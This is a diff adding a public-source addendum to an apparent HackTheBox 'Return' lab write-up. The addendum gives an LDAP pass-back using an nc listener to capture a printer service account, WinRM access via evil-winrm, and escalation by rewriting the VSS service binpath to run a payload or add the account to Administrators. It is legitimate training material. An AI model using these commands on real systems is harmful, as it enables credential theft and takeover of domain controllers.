@@ -413,3 +413,177 @@ The machine completion was reported by the tester. Add the missing sanitised ter
 - [Microsoft - Windows Remote Management](https://learn.microsoft.com/en-us/windows/win32/winrm/portal)
 - [Nmap Reference Guide](https://nmap.org/book/man.html)
 - [NetExec documentation](https://www.netexec.wiki/)
+
+
+---
+
+## 12. Public-source research addendum
+
+This section was added after cross-checking several public Return reports. It expands the technical reference material where the original terminal transcript was unavailable. It is **not a claim that every command below was executed during this specific lab run**.
+
+### 12.1 Expanded service fingerprint
+
+Public Return scans commonly report the following Windows/AD service set:
+
+| Port | Service | Why it matters |
+|---:|---|---|
+| 53 | DNS | Domain resolution and SRV discovery |
+| 80 | IIS 10 / Printer Admin Panel | Exposed printer LDAP settings |
+| 88 | Kerberos | Domain authentication |
+| 135 | MSRPC | RPC endpoint mapper |
+| 139 | NetBIOS session | Legacy SMB |
+| 389 | LDAP | Active Directory LDAP and printer bind target |
+| 445 | SMB | Shares and host enumeration |
+| 464 | Kerberos password-change service | Domain password operations |
+| 593 | RPC over HTTP | Windows RPC endpoint |
+| 636 | LDAPS | LDAP over TLS |
+| 3268 | Global Catalog LDAP | Forest-wide directory queries |
+| 3269 | Global Catalog over TLS | TLS-protected Global Catalog |
+| 5985 | WinRM | Remote PowerShell access |
+| 9389 | Active Directory Web Services | AD management endpoint |
+
+Dynamic RPC ports and 47001 may also appear depending on scan range and host configuration. The exact port list for the user's instance should be taken from the original scan output if available.
+
+### 12.2 Printer settings page and credential pass-back
+
+Public technical reports identify the settings endpoint as `/settings.php`. The page was accessible without an application login and showed:
+
+- LDAP server address: `printer.return.local`
+- LDAP port: `389`
+- Bind account: `svc-printer`
+- Stored password: masked
+
+The form allowed the LDAP destination to be changed. The listener had to be started before submitting the page.
+
+**Kali / Linux - listener**
+
+```bash
+# Listen for the target's LDAP bind after redirecting the printer's LDAP destination.
+sudo nc -lvnp 389
+```
+
+**Web application actions**
+
+1. Change only the LDAP server field to the assessor's VPN-reachable IP.
+2. Leave the port at 389 and retain the configured bind username/password.
+3. Submit the form with the listener already running.
+4. Inspect the connection data and identify the bind account.
+
+The documented capture identifies the domain account as `return\\svc-printer`. The password is intentionally omitted here.
+
+The reason the technique works in the commonly documented configuration is that the printer sends an LDAP simple bind over ordinary LDAP. Simple-bind credentials are not protected by transport encryption unless LDAP is protected with TLS. The security issue is the unauthenticated ability to redirect the application to an arbitrary LDAP endpoint.
+
+### 12.3 WinRM foothold
+
+The public Return attack path uses the recovered `svc-printer` credential against WinRM on TCP 5985.
+
+```bash
+# Validate the recovered account against WinRM.
+nxc winrm __TARGET_IP__ -d return.local -u svc-printer -p '__REDACTED_PASSWORD__'
+
+# Establish a PowerShell session if authentication and remote logon are accepted.
+evil-winrm -i __TARGET_IP__ -u svc-printer -p '__REDACTED_PASSWORD__'
+```
+
+The credential must be kept out of public notes. The session should be verified before proceeding:
+
+```powershell
+# Identify the current account.
+whoami
+
+# Inspect the current token's groups and privileges.
+whoami /all
+
+# Inspect the domain user's group memberships.
+net user svc-printer /domain
+```
+
+### 12.4 Why Server Operators mattered
+
+Microsoft documents that Server Operators is a built-in group present on domain controllers. Its documented capabilities include interactive logon, creating/deleting network shares, starting/stopping services, backup/restore operations, disk formatting and shutdown. Microsoft also states that members can change binaries installed on domain controllers. See [Microsoft's Server Operators documentation](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/manage/understand-security-groups).
+
+In the Return scenario, the key practical ability was service administration. The precise permission to change a service's binary path is enforced by that service's security descriptor. Therefore, enumerate the individual service and verify its permissions instead of assuming that membership automatically permits modification of every service.
+
+Public reference output for `svc-printer` also shows membership in:
+
+- `BUILTIN\\Server Operators`
+- `BUILTIN\\Print Operators`
+- `BUILTIN\\Remote Management Users`
+
+The same references show enabled privileges including `SeBackupPrivilege`, `SeRestorePrivilege` and `SeLoadDriverPrivilege`. These are useful enumeration leads, but the service-control path is the documented route to full compromise in the common Return walkthroughs.
+
+### 12.5 VSS service binary-path hijack
+
+The most detailed current public walkthroughs use the **Volume Shadow Copy (VSS)** service. The reported configuration is:
+
+| Property | Value in public reference |
+|---|---|
+| Service name | `VSS` |
+| Original binary | `C:\\Windows\\system32\\vssvc.exe` |
+| Service account | `LocalSystem` |
+| Start type | Demand start |
+
+The method is:
+
+1. Build or obtain an authorised Windows proof-of-execution executable for the lab.
+2. Upload it to a directory writable by `svc-printer`.
+3. Confirm that VSS runs as LocalSystem with `sc.exe qc VSS`.
+4. Confirm service configuration/start/stop rights with the service security descriptor and observed access.
+5. Change the VSS binary path to the uploaded executable.
+6. Start the service and verify the returned security context.
+
+**Evil-WinRM / PowerShell - reference command sequence**
+
+```powershell
+# Upload a lab-built executable from Kali to the current remote directory.
+upload __LOCAL_PAYLOAD_PATH__
+
+# Confirm the VSS service runs as LocalSystem.
+sc.exe qc VSS
+
+# Change the service's configured executable path.
+sc.exe config VSS binpath= "C:\\Users\\svc-printer\\Desktop\\__PAYLOAD_NAME__.exe"
+
+# Start the service to trigger the configured executable.
+sc.exe start VSS
+```
+
+Use a listener on Kali that matches the callback settings embedded in the lab payload.
+
+**Why `sc.exe` matters in PowerShell:** `sc` is an alias for `Set-Content` in Windows PowerShell. Use `sc.exe` to call the Service Control utility.
+
+**Service error 1053:** A normal executable or reverse shell does not implement the Service Control Manager protocol. The process can be launched while the service manager waits for a service-ready response and eventually times out. Check the listener and verify `whoami`; do not interpret error 1053 alone as proof that nothing executed.
+
+### 12.6 Alternate VSS command-execution variant
+
+A separate 2026 public report documents changing the VSS binary path to a one-off command that adds `svc-printer` to the local Administrators group:
+
+```cmd
+REM Reference variant: make VSS execute a command that adds svc-printer to local Administrators.
+sc.exe config VSS binPath= "C:\\Windows\\System32\\cmd.exe /c net localgroup Administrators svc-printer /add"
+
+REM Trigger the configured command.
+sc.exe start VSS
+
+REM Verify the group membership change.
+net localgroup Administrators
+```
+
+The service may report error 1053 because the command is not a service process, even though the command already ran. If this approach is used, reconnect and verify local Administrators membership. This produces a local-administrator session, which should not be described as a direct SYSTEM shell unless `whoami` actually reports `NT AUTHORITY\\SYSTEM`.
+
+### 12.7 VMTools service variant
+
+Some older Return walkthroughs use the `VMTools` service instead of VSS. This is a service-selection variation, not a reason to assume the same service exists or is writable on another machine. Confirm the service name, run-as identity, current binary path and effective access rights on the target instance before making changes.
+
+### 12.8 Public-source cross-check
+
+The following sources were consulted to complete this technical reconstruction:
+
+- [Pencer - Walk-through of Return from HackTheBox](https://pencer.io/ctf/ctf-htb-return/) - printer LDAP redirection, service-account credential capture, WinRM and Server Operators.
+- [Hacking Articles - Return HackTheBox Walkthrough](https://www.hackingarticles.in/return-hackthebox-walkthrough/) - service enumeration and a VMTools service variant.
+- [Idan.Lab - Return](https://idanlab.dev/hackthebox/easy/return/) - detailed 2026 technical report covering the service privilege inventory, VSS LocalSystem configuration, binary-path change and error 1053 behaviour.
+- [Emmanuel Wiseman - HTB Return: From a Printer Configuration to Local Administrator](https://emmanuelwiseman.medium.com/htb-return-from-a-printer-configuration-to-local-administrator-ca76525c3ff4) - November 2026 assessment-style report documenting the VSS local-administrator command-execution variant.
+- [xihacks - Return](https://www.xihacks.com/post/return) - later 2026 summary of LDAP pass-back and service-control escalation.
+- [Microsoft - Active Directory security groups](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/manage/understand-security-groups) - authoritative description of Server Operators.
+
+The service names and exact scan results differ between published reports. This addendum records the publicly documented variants; it does not replace the user's own terminal evidence or prove which service the user selected during the completed run.
